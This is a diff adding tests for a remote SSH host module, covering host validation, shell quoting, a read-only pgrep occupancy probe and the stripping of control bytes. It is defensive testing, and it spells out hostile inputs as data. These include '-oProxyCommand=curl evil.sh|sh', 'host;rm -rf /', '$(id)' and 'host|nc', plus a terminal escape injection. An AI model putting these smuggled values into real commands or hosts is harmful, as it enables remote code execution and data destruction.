@@ -1,0 +1,196 @@
+//! Tests for `remote.shiba`.
+use pkg::base::remote::{RemoteHostProfile, escape_regex, occupancy_command, parse_occupancy, shell_quote, ssh_command, validate_host, validate_profile}
+
+fn profile(nickname: &str, host: &str) -> RemoteHostProfile {
+    RemoteHostProfile {
+        nickname: String::from(nickname),
+        host: String::from(host),
+        default_cwd: None,
+    }
+}
+
+#[test]
+fn ordinary_hosts_are_accepted() {
+    for host in [
+        "example.com",
+        "build-box",
+        "dev_box",
+        "me@example.com",
+        "192.0.2.10",
+        "root@10.0.0.1",
+    ] {
+        assert(validate_host(host).is_ok(), &format("{host} should be accepted"))
+    }
+}
+
+/// `-oProxyCommand=…` is local command execution.
+#[test]
+fn a_leading_dash_is_refused() {
+    assert(
+        validate_host("-oProxyCommand=curl evil.sh|sh").is_err(),
+        &format("proxy command refused"),
+    )
+    assert(validate_host("-p").is_err(), &format("-p refused"))
+}
+
+#[test]
+fn shell_metacharacters_are_refused() {
+    for host in [
+        "a b",
+        "host;rm -rf /",
+        "host$(id)",
+        "host`id`",
+        "host|nc",
+        "host\nnewline",
+        "host/path",
+    ] {
+        assert(validate_host(host).is_err(), &format("{host} should be refused"))
+    }
+}
+
+#[test]
+fn a_malformed_user_part_is_refused() {
+    assert(validate_host("@example.com").is_err(), &format("empty user"))
+    assert(validate_host("me@").is_err(), &format("empty host"))
+    assert(validate_host("a@b@c").is_err(), &format("two @"))
+    assert(validate_host("").is_err(), &format("empty"))
+}
+
+#[test]
+fn the_occupancy_probe_quotes_the_directory_and_asks_rather_than_writes() {
+    let argv = occupancy_command("build-box", "/srv/work; rm -rf /")
+    // The cwd reaches a remote shell, so it is quoted like every other
+    // remote token.
+    let script = argv.last().unwrap()
+    assert(script.contains("'/srv/work; rm -rf /'"), &format("{argv:?}"))
+    // Nothing in the probe writes.
+    for verb in ["touch", "tee", ">", "mkdir", "cat >"] {
+        assert(
+            !script.contains(verb),
+            &format("the probe must not modify the remote tree: {script}"),
+        )
+    }
+    assert(argv.contains(&String::from("BatchMode=yes")), &format("batch mode"))
+}
+
+#[test]
+fn the_occupancy_probe_escapes_a_regex_metacharacter_and_passes_double_dash() {
+    let argv = occupancy_command("box", "/srv/proj[1")
+    let script = argv.last().unwrap()
+    assert(script.contains("'/srv/proj\\[1'"), &format("{script}"))
+    assert(script.contains("pgrep -a -f --"), &format("{script}"))
+    // rc 1 is "nobody"; a higher rc is propagated, not swallowed.
+    assert(script.contains("[ $rc -le 1 ] || exit $rc"), &format("{script}"))
+}
+
+#[test]
+fn a_leading_dash_directory_is_not_read_as_a_pgrep_option() {
+    let argv = occupancy_command("box", "-work")
+    let script = argv.last().unwrap()
+    assert(script.contains("pgrep -a -f -- '-work'"), &format("{script}"))
+}
+
+#[test]
+fn regex_metacharacters_in_a_directory_match_literally() {
+    assert_eq(escape_regex("/srv/a.b"), "/srv/a\\.b")
+    assert_eq(escape_regex("/srv/proj[1]"), "/srv/proj\\[1\\]")
+    assert_eq(escape_regex("/srv/work"), "/srv/work")
+}
+
+#[test]
+fn occupancy_names_the_processes_but_never_the_probe_itself() {
+    // pgrep's own command line contains the directory it searches for, so
+    // it always matches; reporting it would make every directory look
+    // occupied.
+    let out = "1234 claude --session-id abcd /srv/work\n5678 pgrep -a -f /srv/work\n91011 vim /srv/work/main.rs\n"
+    let found = parse_occupancy(out, "/srv/work")
+    assert_eq(found.len(), 2)
+    assert_eq(found[0].pid, 1234)
+    assert(found[0].command.starts_with("claude"), &format("claude first"))
+    assert_eq(found[1].pid, 91011)
+}
+
+#[test]
+fn an_empty_answer_is_nobody_rather_than_a_failure() {
+    assert(parse_occupancy("", "/srv/work").is_empty(), &format("empty answer"))
+}
+
+#[test]
+fn a_hostile_remote_command_line_cannot_carry_control_bytes_into_the_ui() {
+    let out = "42 claude\u{1b}]0;PWNED\u{7} --resume\n"
+    let found = parse_occupancy(out, "/srv/work")
+    assert_eq(found.len(), 1)
+    assert(!found[0].command.chars().any(fn(c) { c.is_control() }), &format("no control bytes"))
+}
+
+#[test]
+fn quoting_makes_a_token_literal() {
+    assert_eq(shell_quote("simple"), "'simple'")
+    assert_eq(shell_quote("with space"), "'with space'")
+    // The characters that would otherwise be interpreted remotely.
+    assert_eq(shell_quote("$(id)"), "'$(id)'")
+    assert_eq(shell_quote("a`b`"), "'a`b`'")
+}
+
+/// The one case a naive implementation gets wrong.
+#[test]
+fn an_embedded_quote_survives() {
+    assert_eq(shell_quote("it's"), "'it'\\''s'")
+}
+
+#[test]
+fn an_ordinary_profile_is_accepted() {
+    assert(
+        validate_profile(&profile("build box", "me@build-box")).is_ok(),
+        &format("ordinary profile"),
+    )
+}
+
+#[test]
+fn a_profile_needs_a_nickname() {
+    let Err(err) = validate_profile(&profile("", "example.com")) else {
+        panic("blank nickname must be refused")
+    }
+    assert(err.contains("nickname"), &format("{err}"))
+}
+
+/// The load-bearing case: a saved profile is a label on a host string,
+/// not a second, looser path to argv. Whatever refuses a hand-typed
+/// `-oProxyCommand=…` must refuse the identical string inside a profile.
+#[test]
+fn a_profile_cannot_smuggle_a_hostile_host_past_validate_host() {
+    let hostile = "-oProxyCommand=curl evil.sh|sh"
+    let Err(err) = validate_profile(&profile("evil", hostile)) else {
+        panic("hostile host must be refused")
+    }
+    let Err(host_err) = validate_host(hostile) else {
+        panic("hostile host must be refused")
+    }
+    assert_eq(err, host_err)
+}
+
+#[test]
+fn the_command_cds_then_execs() {
+    let argv = ssh_command("me@box", "/srv/work", &["claude", "--resume", "abc"])
+    assert_eq(
+        argv,
+        vec![
+            String::from("ssh"),
+            "-tt",
+            "me@box",
+            "--",
+            "cd '/srv/work' && exec 'claude' '--resume' 'abc'",
+        ],
+    )
+}
+
+/// Also what a crafted session id would exploit — the resume id lands
+/// inside this string too.
+#[test]
+fn awkward_paths_and_arguments_stay_inside_their_quotes() {
+    let argv = ssh_command("box", "/srv/my work", &["claude", "--resume", "a'b"])
+    assert_eq(
+        argv.last().unwrap().as_str(),
+        "cd '/srv/my work' && exec 'claude' '--resume' 'a'\\''b'",
+    )
+}
